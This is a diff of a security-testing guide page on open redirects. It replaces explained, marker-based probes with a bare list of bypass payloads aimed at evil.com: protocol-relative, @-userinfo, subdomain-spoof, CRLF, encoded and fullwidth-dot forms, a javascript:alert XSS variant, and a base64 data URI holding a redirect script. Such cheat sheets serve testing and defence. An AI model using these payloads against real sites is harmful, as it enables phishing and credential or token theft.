@@ -37,107 +37,132 @@ An open redirect lets user-controlled input choose a destination outside the int
 
 <details open>
 
-<summary>Destination Parameters</summary>
+<summary>Protocol Tricks</summary>
 
-{% code title="Inspect a redirect without following it" overflow="wrap" %}
-```bash
-curl -sS -D - -o /dev/null --get 'https://app.example/continue' --data-urlencode 'next=https://other.example/redirect-marker'
-```
-{% endcode %}
-
-Record status and Location. JavaScript-based redirects require browser inspection.
-
-{% code title="Compare common destination fields" overflow="wrap" %}
+{% code title="Protocol-relative redirect" overflow="wrap" %}
 ```text
-next=https://other.example/marker
-returnUrl=https://other.example/marker
-redirect_uri=https://other.example/marker
-continue=https://other.example/marker
+//evil.com
 ```
 {% endcode %}
 
-Only parameters actually used by the endpoint matter; names are discovery candidates.
-
-{% code title="Try a scheme-relative destination" overflow="wrap" %}
+{% code title="Direct absolute URL" overflow="wrap" %}
 ```text
-//other.example/redirect-marker
+https://evil.com
 ```
 {% endcode %}
 
-The browser inherits the current scheme. Check whether the application requires a local relative path.
+{% code title="JavaScript protocol (XSS variant)" overflow="wrap" %}
+```text
+javascript:alert(document.domain)
+```
+{% endcode %}
+
+{% code title="Data URI redirect" overflow="wrap" %}
+```text
+data:text/html;base64,PHNjcmlwdD5sb2NhdGlvbj0naHR0cHM6Ly9ldmlsLmNvbSc8L3NjcmlwdD4=
+```
+{% endcode %}
+
+{% code title="Backslash protocol-relative" overflow="wrap" %}
+```text
+\\evil.com
+```
+{% endcode %}
+
+{% code title="Escaped slashes" overflow="wrap" %}
+```text
+\/\/evil.com
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Parser and Encoding Differences</summary>
+<summary>URL Parser Confusion</summary>
 
-{% code title="Probe userinfo confusion" overflow="wrap" %}
+{% code title="@ sign — userinfo trick" overflow="wrap" %}
 ```text
-https://app.example@other.example/redirect-marker
+https://trusted.com@evil.com
 ```
 {% endcode %}
 
-The hostname is other.example; app.example is userinfo.
-
-{% code title="Probe hostname suffix validation" overflow="wrap" %}
+{% code title="URL-encoded @ sign" overflow="wrap" %}
 ```text
-https://app.example.other.example/redirect-marker
-https://other-app.example/redirect-marker
+https://trusted.com%40evil.com
 ```
 {% endcode %}
 
-Both destinations are different hosts from app.example.
-
-{% code title="Compare encoded separators" overflow="wrap" %}
+{% code title="Fragment bypass" overflow="wrap" %}
 ```text
-%2F%2Fother.example%2Fredirect-marker
-%252F%252Fother.example%252Fredirect-marker
+https://evil.com#trusted.com
 ```
 {% endcode %}
 
-Single and double encoding only work when decoding stages produce an external URL.
-
-{% code title="Inspect a backslash variant" overflow="wrap" %}
+{% code title="Query string bypass" overflow="wrap" %}
 ```text
-https:\\other.example\redirect-marker
+https://evil.com?trusted.com
 ```
 {% endcode %}
 
-Special-scheme browser URL parsing can normalize backslashes. Server parsers may behave differently.
-
-{% code title="Resolve a candidate in the browser" overflow="wrap" %}
-```javascript
-const u = new URL("//other.example/redirect-marker", "https://app.example/");
-console.log({href: u.href, origin: u.origin, hostname: u.hostname});
+{% code title="Subdomain spoof" overflow="wrap" %}
+```text
+https://trusted.com.evil.com
 ```
 {% endcode %}
 
-This checks URL parsing, not whether the server accepts the input.
+{% code title="Domain suffix confusion" overflow="wrap" %}
+```text
+https://eviltrusted.com
+```
+{% endcode %}
+
+{% code title="CRLF in path" overflow="wrap" %}
+```text
+/%0d/evil.com
+```
+{% endcode %}
+
+{% code title="Path traversal redirect" overflow="wrap" %}
+```text
+/evil.com/%2f..
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Chains and Context</summary>
+<summary>Encoding Bypass</summary>
 
-{% code title="Record a redirect chain" overflow="wrap" %}
-```bash
-curl -sS -L --max-redirs 5 -D - -o /dev/null 'https://app.example/continue?next=https%3A%2F%2Fother.example%2Fmarker'
-```
-{% endcode %}
-
-Each hop may apply different validation. Keep cookies and tokens out of unrelated destinations.
-
-{% code title="Compare local paths and external targets" overflow="wrap" %}
+{% code title="URL-encoded slashes" overflow="wrap" %}
 ```text
-/dashboard
-/dashboard?next=https://other.example/marker
-https://other.example/marker
+https:%2f%2fevil.com
 ```
 {% endcode %}
 
-A local intermediate page can redirect again; inspect the full chain rather than the first hop.
+{% code title="Fully URL-encoded" overflow="wrap" %}
+```text
+%68%74%74%70%73%3a%2f%2f%65%76%69%6c%2e%63%6f%6d
+```
+{% endcode %}
+
+{% code title="Encoded colon and slashes" overflow="wrap" %}
+```text
+https%3A%2F%2Fevil.com
+```
+{% endcode %}
+
+{% code title="Fullwidth dot bypass" overflow="wrap" %}
+```text
+http://evil.com%E3%80%82
+```
+{% endcode %}
+
+{% code title="Unicode dot alternative" overflow="wrap" %}
+```text
+//evil%E3%80%82com
+```
+{% endcode %}
 
 </details>
-
